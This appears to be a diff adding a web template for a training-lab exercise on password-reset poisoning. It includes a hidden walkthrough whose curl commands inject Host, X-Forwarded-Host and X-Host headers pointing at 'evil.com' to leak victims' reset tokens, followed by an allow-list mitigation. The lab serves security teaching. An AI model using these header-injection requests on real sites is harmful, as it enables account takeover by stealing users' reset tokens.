@@ -1,0 +1,206 @@
+{% extends "base.html" %}
+{% block title %}密码重置投毒 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <div class="lab-description">
+      <div class="lang-content" data-lang="es">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mb-2">
+          服务器使用 <code>Host</code> 头（或其他覆盖头）构建重置邮件的 URL，且未经验证。
+          如果攻击者注入一个恶意域名，受害者将收到一个指向攻击者服务器的链接，令牌便会泄露。
+        </p>
+        <p class="text-xs text-gray-500">
+          {% if difficulty == 'easy' %}提示：尝试用 Burp Suite 修改 <code>Host</code> 头。
+          {% elif difficulty == 'medium' %}提示：如果存在 <code>X-Forwarded-Host</code>，服务器会信任它。
+          {% else %}提示：寻找其他主机覆盖头（<code>X-Host</code>）。{% endif %}
+        </p>
+      </div>
+      <div class="lang-content" data-lang="en" style="display:none">
+        <p class="text-sm text-gray-600 dark:text-gray-400 mb-2">
+          服务器使用 <code>Host</code> 头（或其他覆盖头）构建重置邮件的 URL，且未经验证。
+          如果攻击者注入一个恶意域名，受害者将收到一个指向攻击者服务器的链接，令牌便会泄露。
+        </p>
+        <p class="text-xs text-gray-500">
+          {% if difficulty == 'easy' %}提示：尝试用 Burp Suite 修改 <code>Host</code> 头。
+          {% elif difficulty == 'medium' %}提示：如果存在 <code>X-Forwarded-Host</code>，服务器会信任它。
+          {% else %}提示：寻找其他主机覆盖头（<code>X-Host</code>）。{% endif %}
+        </p>
+      </div>
+    </div>
+  </div>
+
+  {% if flag %}
+  <div class="hl-card mb-4" style="border-color:rgba(34,197,94,.4);background:rgba(34,197,94,.06)">
+    <div class="text-sm font-semibold text-green-400 mb-1">
+      <span class="lang-content" data-lang="es">令牌已捕获 — 密码已被泄露</span>
+      <span class="lang-content" data-lang="en" style="display:none">令牌已捕获 — 密码已被泄露</span>
+    </div>
+    <code class="text-sm font-mono text-green-400">{{ flag }}</code>
+  </div>
+  {% endif %}
+
+  {% if error %}
+  <div class="hl-card mb-4" style="border-color:rgba(239,68,68,.3)">
+    <div class="text-xs text-red-400 font-mono">{{ error }}</div>
+  </div>
+  {% endif %}
+
+  {% if last_poisoned %}
+  <div class="hl-card mb-4" style="border-color:rgba(239,68,68,.4);background:rgba(239,68,68,.06)">
+    <div class="text-xs font-semibold text-red-400 mb-1">
+      <span class="lang-content" data-lang="es">攻击成功 — 重置链接指向你的服务器</span>
+      <span class="lang-content" data-lang="en" style="display:none">攻击成功 — 重置链接指向你的服务器</span>
+    </div>
+    <code class="text-xs font-mono text-red-300 break-all">{{ last_link }}</code>
+  </div>
+  {% endif %}
+
+  <!-- Reset request form -->
+  <div class="hl-card mb-4">
+    <h2 class="text-sm font-semibold mb-4" style="color:var(--hl-primary)">
+      <span class="lang-content" data-lang="es">请求密码重置</span>
+      <span class="lang-content" data-lang="en" style="display:none">请求密码重置</span>
+    </h2>
+    <form method="POST" action="/reset_poisoning/request" class="space-y-4">
+      <div>
+        <label class="block text-xs text-gray-500 mb-1">邮箱</label>
+        <input type="text" name="email" value="victim@example.com"
+               class="hl-input font-mono" autocomplete="off">
+      </div>
+      <button type="submit" class="btn-primary">
+        <span class="lang-content" data-lang="es">发送重置链接</span>
+        <span class="lang-content" data-lang="en" style="display:none">发送重置链接</span>
+      </button>
+    </form>
+  </div>
+
+  <!-- Simulated inbox -->
+  {% if inbox %}
+  <div class="hl-card mb-4">
+    <div class="flex items-center justify-between mb-3">
+      <h2 class="text-sm font-semibold" style="color:var(--hl-primary)">
+        <span class="lang-content" data-lang="es">模拟收件箱</span>
+        <span class="lang-content" data-lang="en" style="display:none">模拟收件箱</span>
+      </h2>
+      <form method="POST" action="/reset_poisoning/clear">
+        <button type="submit" class="text-xs px-2 py-1 rounded font-mono"
+                style="background:rgba(255,255,255,.05);color:#6b7280;border:1px solid rgba(255,255,255,.1)">
+          <span class="lang-content" data-lang="es">清空</span>
+          <span class="lang-content" data-lang="en" style="display:none">清空</span>
+        </button>
+      </form>
+    </div>
+
+    <div class="space-y-2">
+      {% for email in inbox | reverse %}
+      <div style="background:rgba(255,255,255,.03);border:1px solid rgba(255,255,255,.07);border-radius:8px;padding:12px;font-family:monospace;font-size:12px">
+        <div class="flex items-center justify-between mb-1">
+          <div style="color:#94a3b8"><span style="color:#64748b">收件人：</span> {{ email.to }}</div>
+          <div class="flex items-center gap-2">
+            <span style="color:#475569;font-size:10px">{{ email.timestamp }}</span>
+            {% if email.poisoned %}
+            <span style="background:rgba(239,68,68,.15);color:#f87171;font-size:10px;padding:1px 6px;border-radius:4px;font-weight:600">已投毒</span>
+            {% else %}
+            <span style="background:rgba(34,197,94,.12);color:#4ade80;font-size:10px;padding:1px 6px;border-radius:4px;font-weight:600">安全</span>
+            {% endif %}
+          </div>
+        </div>
+        <div style="color:#64748b;margin-bottom:6px"><span style="color:#64748b">主题：</span> <span style="color:#94a3b8">密码重置请求</span></div>
+        <div style="color:#64748b;margin-bottom:4px">
+          <span class="lang-content" data-lang="es">点击链接重置你的密码：</span>
+          <span class="lang-content" data-lang="en" style="display:none">点击链接重置你的密码：</span>
+        </div>
+        <div style="margin-left:8px">
+          <a href="{{ email.link }}"
+             class="break-all"
+             style="color:{% if email.poisoned %}#f87171{% else %}#4ade80{% endif %}">{{ email.link }}</a>
+        </div>
+        {% if email.poisoned %}
+        <div style="margin-top:6px;font-size:10px;color:#ef4444">
+          <span class="lang-content" data-lang="es">注入的主机：<code>{{ email.host_used }}</code></span>
+          <span class="lang-content" data-lang="en" style="display:none">注入的主机：<code>{{ email.host_used }}</code></span>
+        </div>
+        {% endif %}
+      </div>
+      {% endfor %}
+    </div>
+  </div>
+  {% endif %}
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单模式 — 通过 Host 头投毒</h3>
+    <p>服务器构建重置 URL 的方式是 <code>f"http://{request.host}/reset_poisoning/confirm/{token}"</code>。<br>
+    如果你在请求中修改 Host 头，生成的链接将使用你的域名。</p>
+    <ol>
+      <li>用 Burp Suite 拦截 <code>POST /reset_poisoning/request</code>。</li>
+      <li>将 <code>Host: TARGET_IP</code> 头替换为 <code>Host: evil.com</code>。</li>
+      <li>生成的邮件将包含 <code>http://evil.com/reset_poisoning/confirm/TOKEN</code>。</li>
+      <li>当受害者点击时，令牌会发送到你的服务器。</li>
+    </ol>
+    <pre>curl -X POST http://{{ target_ip }}/reset_poisoning/request \
+  -H "Host: evil.com" \
+  -d "email=victim@example.com"</pre>
+
+    <h3>中等模式 — 通过 X-Forwarded-Host 投毒</h3>
+    <p>Host 已被验证，但服务器信任 <code>X-Forwarded-Host</code>（常见于配置错误的反向代理）。</p>
+    <pre>curl -X POST http://{{ target_ip }}/reset_poisoning/request \
+  -H "X-Forwarded-Host: evil.com" \
+  -d "email=victim@example.com"</pre>
+
+    <h3>困难模式 — 通过 X-Host 投毒</h3>
+    <p>前面两个头均被忽略。服务器还会处理 <code>X-Host</code>，模拟一个重写主机的旧版代理。</p>
+    <pre>curl -X POST http://{{ target_ip }}/reset_poisoning/request \
+  -H "X-Host: evil.com" \
+  -d "email=victim@example.com"</pre>
+    <p>一旦收件箱中出现被投毒的链接，点击它，服务器就会处理并返回 flag。</p>
+
+    <h3>缓解措施</h3>
+    <pre># 配置允许的主机白名单
+ALLOWED_HOSTS = ['myapp.com', 'www.myapp.com']
+if request.host not in ALLOWED_HOSTS:
+    abort(400)</pre>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>简单模式 — 通过 Host 头投毒</h3>
+    <p>服务器构建重置 URL 的方式是 <code>f"http://{request.host}/reset_poisoning/confirm/{token}"</code>。<br>
+    如果你在请求中修改 Host 头，生成的链接将使用你的域名。</p>
+    <ol>
+      <li>用 Burp Suite 拦截 <code>POST /reset_poisoning/request</code>。</li>
+      <li>将 <code>Host: TARGET_IP</code> 头替换为 <code>Host: evil.com</code>。</li>
+      <li>生成的邮件将包含 <code>http://evil.com/reset_poisoning/confirm/TOKEN</code>。</li>
+      <li>当受害者点击时，令牌会发送到你的服务器。</li>
+    </ol>
+    <pre>curl -X POST http://{{ target_ip }}/reset_poisoning/request \
+  -H "Host: evil.com" \
+  -d "email=victim@example.com"</pre>
+
+    <h3>中等模式 — 通过 X-Forwarded-Host 投毒</h3>
+    <p>Host 已被验证，但服务器信任 <code>X-Forwarded-Host</code>（常见于配置错误的反向代理）。</p>
+    <pre>curl -X POST http://{{ target_ip }}/reset_poisoning/request \
+  -H "X-Forwarded-Host: evil.com" \
+  -d "email=victim@example.com"</pre>
+
+    <h3>困难模式 — 通过 X-Host 投毒</h3>
+    <p>前面两个头均被忽略。服务器还会处理 <code>X-Host</code>，模拟一个重写主机的旧版代理。</p>
+    <pre>curl -X POST http://{{ target_ip }}/reset_poisoning/request \
+  -H "X-Host: evil.com" \
+  -d "email=victim@example.com"</pre>
+    <p>一旦收件箱中出现被投毒的链接，点击它，服务器就会处理并返回 flag。</p>
+
+    <h3>缓解措施</h3>
+    <pre>ALLOWED_HOSTS = ['myapp.com', 'www.myapp.com']
+if request.host not in ALLOWED_HOSTS:
+    abort(400)</pre>
+
+    <h3>工具</h3>
+    <div><span class="tools-badge">Burp Suite</span> <span class="tools-badge">curl</span></div>
+  </div>
+</div>
+{% endblock %}
